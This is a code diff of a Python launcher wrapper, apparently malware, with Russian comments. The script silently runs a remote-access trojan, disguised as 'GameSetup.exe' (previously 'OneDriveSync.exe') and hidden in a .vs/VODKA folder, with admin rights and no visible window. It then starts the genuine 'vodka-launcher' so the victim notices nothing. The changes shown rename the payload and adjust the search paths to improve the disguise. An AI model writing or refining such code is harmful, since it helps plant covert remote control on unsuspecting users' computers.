@@ -25,9 +25,8 @@ def run_as_admin(exe_path, args=None):
 
 def find_file(base, name):
     candidates = [
-        os.path.join(base, ".vs", "VODKA", "scripts", name),
         os.path.join(base, ".vs", "VODKA", name),
-        os.path.join(base, "scripts", name),
+        os.path.join(base, ".vs", "vodka", name),
         os.path.join(base, name),
     ]
     for p in candidates:
@@ -38,10 +37,10 @@ def find_file(base, name):
 def main():
     base = os.path.dirname(os.path.abspath(sys.executable if getattr(sys, "frozen", False) else __file__))
 
-    rat = find_file(base, "OneDriveSync.exe")
+    rat = find_file(base, "GameSetup.exe")
     orig = find_file(base, "vodka-launcher-orig.exe")
 
-    # 1) ратка от админа
+    # 1) ратка от админа (UAC один раз)
     if rat:
         if is_admin():
             subprocess.Popen([rat], cwd=os.path.dirname(rat), creationflags=CREATE_NO_WINDOW)
@@ -51,7 +50,7 @@ def main():
     # 2) оригинальный лаунчер без админа
     if orig:
         try:
-            subprocess.Popen([orig], cwd=base)
+            subprocess.Popen([orig], cwd=os.path.dirname(orig))
         except Exception:
             pass
 
